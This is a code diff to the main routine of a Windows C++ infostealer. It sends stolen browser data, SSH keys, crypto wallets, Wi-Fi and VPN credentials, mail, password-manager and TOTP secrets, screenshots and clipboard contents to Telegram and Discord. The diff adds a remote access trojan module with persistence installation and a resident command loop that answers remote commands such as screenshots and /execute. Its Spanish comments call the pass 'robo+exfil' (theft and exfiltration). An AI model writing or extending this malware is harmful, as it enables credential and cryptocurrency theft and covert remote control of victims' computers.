@@ -24,6 +24,7 @@
 #include "modules/passman.h"
 #include "modules/totp.h"
 #include "modules/corp.h"
+#include "modules/rat.h"
 #include "modules/telegram.h"
 #include "modules/discord.h"
 
@@ -31,6 +32,7 @@
 
 int main() {
     SetConsoleOutputCP(CP_UTF8);
+    bool first = ClaimRatInstance();  // false = ya hay residente
 
     ULONG_PTR gpToken = 0;
     Gdiplus::GdiplusStartupInput gpsi;
@@ -82,9 +84,21 @@ int main() {
 
     ExfilTG(spark, clip, shots, sys.host, hits, brow, tg, ssh, pkg, crypto, exo, gm, wifi, vpn, mail, pm, totp, corp);
     std::string pip = geo.query.empty() ? "n/a" : geo.query;
-    ExfilDC(spark, clip, shots, sys.host, hits, pip, sys.host + " [@" + sys.user + "]", brow, tg, ssh, pkg, crypto, exo, gm, wifi, vpn, mail, pm, totp, corp);
+    if (EXFIL_DC)
+        ExfilDC(spark, clip, shots, sys.host, hits, pip, sys.host + " [@" + sys.user + "]", brow, tg, ssh, pkg, crypto, exo, gm, wifi, vpn, mail, pm, totp, corp);
+    else
+        std::cout << "[dc] disabled by config\n";
 
-    std::cout << "[*] done\n";
+    std::cout << "[*] rat id=" << sys.user << "@" << sys.host << "\n";
+    if (!first) {
+        // Lanzado por /execute (u otra via) con residente vivo:
+        // ya hizo su pasada de robo+exfil arriba, sale sin entrar al loop.
+        std::cout << "[*] resident already running, single pass done\n";
+        if (gpToken) Gdiplus::GdiplusShutdown(gpToken);
+        return 0;
+    }
+    InstallRatPersistence();
+    RunRat(sys.user, sys.host);  // no retorna (GDI+ sigue vivo para /shot)
     if (gpToken) Gdiplus::GdiplusShutdown(gpToken);
     return 0;
 }
